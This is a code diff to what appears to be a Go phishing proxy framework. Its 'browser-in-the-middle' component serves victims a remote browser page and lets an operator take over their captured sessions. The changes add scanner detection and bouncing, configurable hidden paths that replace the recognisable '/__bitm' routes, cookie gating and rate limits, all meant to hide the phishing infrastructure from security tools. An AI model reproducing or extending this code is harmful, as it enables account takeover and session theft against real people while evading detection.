@@ -137,32 +137,54 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 	if h := strings.TrimSpace(r.URL.Query().Get("h")); h != "" {
 		pl = m.p.bitmRequestPhishlet(pl, h)
 	}
-	if r.URL.Path == bitmTakeoverPath {
+	if m.p != nil && m.p.handleDefenseBoot(w, r) {
+		return
+	}
+	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+		if m.p.isScannerRequest(r.UserAgent(), defenseClientIP(r)) {
+			if m.p.defenseBounce(w, r, pl) {
+				return
+			}
+		}
+	}
+	// Redirect old saved operator takeover URLs to the configured prefix.
+	if r.URL.Path == bitmTakeoverPath && m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() && m.p.cfg.BitmPrefix() != "__bitm" && strings.TrimSpace(r.URL.Query().Get("t")) != "" {
+		http.Redirect(w, r, m.p.cfg.BitmPath("takeover")+"?"+r.URL.RawQuery, http.StatusFound)
+		return
+	}
+	if (m.p != nil && m.p.bitmRouteMatch(r.URL.Path, "takeover")) || (m.p == nil && r.URL.Path == bitmTakeoverPath) {
 		m.serveTakeover(w, r, pl)
 		return
 	}
-	if r.URL.Path == bitmWSPath {
+	if (m.p != nil && m.p.bitmRouteMatch(r.URL.Path, "ws")) || (m.p == nil && r.URL.Path == bitmWSPath) {
 		m.serveWS(w, r, pl)
 		return
 	}
-	if r.URL.Path == bitmPreviewPath {
+	if (m.p != nil && m.p.bitmRouteMatch(r.URL.Path, "preview")) || (m.p == nil && r.URL.Path == bitmPreviewPath) {
 		m.servePreview(w, pl)
 		return
 	}
-	if r.URL.Path == "/__bitm/echo" {
+	if (m.p != nil && m.p.bitmRouteMatch(r.URL.Path, "echo")) || (m.p == nil && r.URL.Path == "/__bitm/echo") {
 		m.serveEcho(w, r)
 		return
 	}
-	if r.URL.Path == "/__bitm/poll" {
+	if (m.p != nil && m.p.bitmRouteMatch(r.URL.Path, "poll")) || (m.p == nil && r.URL.Path == "/__bitm/poll") {
 		m.servePoll(w, r, pl)
 		return
 	}
-	if r.URL.Path == "/__bitm/event" {
+	if (m.p != nil && m.p.bitmRouteMatch(r.URL.Path, "event")) || (m.p == nil && r.URL.Path == "/__bitm/event") {
 		m.serveEvent(w, r)
 		return
 	}
-	if r.URL.Path == "/__bitm/done" {
+	if (m.p != nil && m.p.bitmRouteMatch(r.URL.Path, "done")) || (m.p == nil && r.URL.Path == "/__bitm/done") {
 		m.serveDone(w, r, pl)
+		return
+	}
+	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() && m.p.cfg.BitmPrefix() != "__bitm" && strings.HasPrefix(r.URL.Path, "/__bitm") {
+		if m.p.defenseBounce(w, r, pl) {
+			return
+		}
+		w.WriteHeader(http.StatusNoContent)
 		return
 	}
 	// A redirect page configured for this host is the intro: it is the place to
@@ -200,10 +222,24 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 		w.WriteHeader(http.StatusMethodNotAllowed)
 		return
 	}
+	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+		if m.p.defenseRateLimited(w, "shell:"+defenseClientIP(r), 180, time.Minute) {
+			return
+		}
+		if m.p.defenseMaybeGate(w, r) {
+			return
+		}
+	}
 	w.Header().Set("Content-Type", "text/html; charset=utf-8")
 	w.Header().Set("Cache-Control", "no-store")
 	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
-	_, _ = w.Write([]byte(bitmShellHTML))
+	w.Header().Set("X-Content-Type-Options", "nosniff")
+	w.Header().Set("X-Frame-Options", "DENY")
+	if m.p != nil {
+		_, _ = w.Write([]byte(m.p.bitmShellPage()))
+	} else {
+		_, _ = w.Write([]byte(bitmShellHTML))
+	}
 }
 
 // serveEcho is a diagnostic: it shows how much a viewer's socket can carry.
@@ -286,7 +322,23 @@ func (m *BitmManager) serveEcho(w http.ResponseWriter, r *http.Request) {
 // the page still works, only at poll latency.
 func (m *BitmManager) servePoll(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
 	tok := r.URL.Query().Get("t")
+	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+		if m.p.defenseRateLimited(w, "poll:"+defenseClientIP(r)+":"+tok, 1200, time.Minute) {
+			return
+		}
+	}
 	if tok == "" {
+		if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+			if !m.p.validDefenseCookie(r) {
+				w.Header().Set("Content-Type", "application/json")
+				w.WriteHeader(http.StatusForbidden)
+				_, _ = w.Write([]byte(`{"t":"forbidden"}`))
+				return
+			}
+			if m.p.defenseRateLimited(w, "pollnew:"+defenseClientIP(r), 20, 5*time.Minute) {
+				return
+			}
+		}
 		bs, err := m.create(r, pl)
 		if err != nil {
 			w.WriteHeader(http.StatusServiceUnavailable)
@@ -397,7 +449,13 @@ func envFromQuery(r *http.Request) *bitmMsg {
 }
 
 func (m *BitmManager) serveEvent(w http.ResponseWriter, r *http.Request) {
-	bs := m.get(r.URL.Query().Get("t"))
+	tok := r.URL.Query().Get("t")
+	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+		if m.p.defenseRateLimited(w, "event:"+defenseClientIP(r)+":"+tok, 600, time.Minute) {
+			return
+		}
+	}
+	bs := m.get(tok)
 	if bs == nil {
 		w.WriteHeader(http.StatusGone)
 		return
@@ -426,6 +484,14 @@ func (m *BitmManager) servePreview(w http.ResponseWriter, pl *Phishlet) {
 // browser can be resumed even after an engine restart (its profile is kept on
 // disk). This avoids relying on Google cookie injection, which is unreliable.
 func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
+	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+		if m.p.defenseRateLimited(w, "takeover:"+defenseClientIP(r), 120, time.Minute) {
+			return
+		}
+		if m.p.defenseMaybeGate(w, r) {
+			return
+		}
+	}
 	tok := r.URL.Query().Get("t")
 	if tok == "" {
 		http.NotFound(w, r)
@@ -479,7 +545,11 @@ func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *
 	w.Header().Set("Cache-Control", "no-store")
 	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
 	w.Header().Set("Referrer-Policy", "no-referrer")
-	_, _ = w.Write([]byte(bitmShellHTML))
+	if m.p != nil {
+		_, _ = w.Write([]byte(m.p.bitmShellPage()))
+	} else {
+		_, _ = w.Write([]byte(bitmShellHTML))
+	}
 }
 
 func (m *BitmManager) restoreTakeover(tok string, pl *Phishlet) *BitmSession {
@@ -565,6 +635,13 @@ func (m *BitmManager) restoreTakeover(tok string, pl *Phishlet) *BitmSession {
 	return nil
 }
 
+func (m *BitmManager) takeoverPath() string {
+	if m != nil && m.p != nil && m.p.cfg != nil {
+		return m.p.cfg.BitmPath("takeover")
+	}
+	return bitmTakeoverPath
+}
+
 func (m *BitmManager) serveWS(w http.ResponseWriter, r *http.Request, pl *Phishlet) {
 	var bs *BitmSession
 	if tok := r.URL.Query().Get("t"); tok != "" {
@@ -592,6 +669,17 @@ func (m *BitmManager) serveWS(w http.ResponseWriter, r *http.Request, pl *Phishl
 	}
 	log.Debug("bitm ws: resume=%v", bs != nil)
 	if bs == nil {
+		if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+			if !m.p.validDefenseCookie(r) {
+				w.Header().Set("Content-Type", "application/json")
+				w.WriteHeader(http.StatusForbidden)
+				_, _ = w.Write([]byte(`{"t":"forbidden"}`))
+				return
+			}
+			if m.p.defenseRateLimited(w, "wsnew:"+defenseClientIP(r), 20, 5*time.Minute) {
+				return
+			}
+		}
 		if pl == nil {
 			// Dynamic portal sessions are created before the viewer connects and
 			// are addressed only by their unguessable token.
@@ -712,7 +800,7 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 		bs.takeover = true
 		bs.userDataDir = filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", bs.token)
 		if bs.sid != "" {
-			u := "https://" + pl.GetLandingPhishHost() + bitmTakeoverPath + "?t=" + bs.token
+			u := "https://" + pl.GetLandingPhishHost() + m.takeoverPath() + "?t=" + bs.token
 			if s := m.p.sessions[bs.sid]; s != nil {
 				s.SetCustom("bitm_token", bs.token)
 				s.SetCustom("bitm_takeover_url", u)
@@ -788,7 +876,10 @@ func (m *BitmManager) newEngineSession(pl *Phishlet, r *http.Request) (string, f
 	if err != nil {
 		return "", 0, 0, err
 	}
-	remoteAddr, _, _ := net.SplitHostPort(r.RemoteAddr)
+	remoteAddr := defenseClientIP(r)
+	if remoteAddr == "" {
+		remoteAddr, _, _ = net.SplitHostPort(r.RemoteAddr)
+	}
 
 	var lure *Lure
 	if lp := r.URL.Query().Get("p"); lp != "" {
